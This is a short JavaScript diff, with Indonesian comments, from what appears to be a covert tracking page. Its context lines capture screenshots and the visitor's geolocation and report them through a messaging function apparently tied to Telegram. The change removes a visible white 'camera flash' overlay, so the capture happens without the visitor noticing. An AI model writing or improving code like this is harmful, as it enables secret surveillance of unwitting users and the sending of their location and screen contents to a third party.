@@ -118,25 +118,7 @@
             }catch(e){
                 await sTG('❌ Screenshot failed')
             }
-        }, 2000); 
-
-        // Flash kamera
-        const flash = document.createElement("div");
-flash.style.cssText = `
-position:fixed;
-top:0;
-left:0;
-width:100%;
-height:100%;
-background:#fff;
-z-index:99999;
-`;
-
-document.body.appendChild(flash);
-
-setTimeout(() => {
-    flash.remove();
-}, 100);
+        }, 2000);
 
         // Menggunakan getCurrentPosition untuk hanya mengirim 1x dan menambahkan link Google Maps
         if(navigator.geolocation){
